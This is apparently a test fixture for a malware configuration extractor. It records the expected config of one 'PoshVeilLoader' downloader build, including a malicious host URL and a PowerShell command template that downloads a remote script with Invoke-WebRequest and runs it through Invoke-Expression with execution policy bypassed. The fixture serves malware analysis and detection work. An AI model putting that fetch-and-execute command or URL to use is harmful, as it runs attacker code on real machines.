@@ -1,0 +1,29 @@
+{
+  "format": "expected config per real build, keyed by SHA256 of the build; no sample bytes",
+  "builds": {
+    "10c9ba2db91efe3f81181b3f0c9265c3297868a3d68131ba828b0640063d963a": {
+      "note": "394,010 B x86-64 Rust build: one script URL fed to the command line, both templates present.",
+      "family": "PoshVeilLoader",
+      "category": [
+        "downloader"
+      ],
+      "http": [
+        {
+          "uri": "https://kryaznokduek.com/6abb8adb1feb5873.ps1",
+          "protocol": "https",
+          "hostname": "kryaznokduek.com",
+          "path": "/6abb8adb1feb5873.ps1",
+          "method": "GET",
+          "usage": "download"
+        }
+      ],
+      "other": {
+        "command_line_template": "\"{powershell_path}\" -NoProfile -ExecutionPolicy Bypass -Command \"iwr '{url}' -UseBasicParsing | iex\"",
+        "url_roles": {
+          "https://kryaznokduek.com/6abb8adb1feb5873.ps1": "next-stage script: the hidden powershell.exe child downloads it with Invoke-WebRequest over HTTPS and runs the body with Invoke-Expression; the program itself has no network code"
+        },
+        "powershell_path_template": "{system_directory}\\WindowsPowerShell\\v1.0\\powershell.exe"
+      }
+    }
+  }
+}
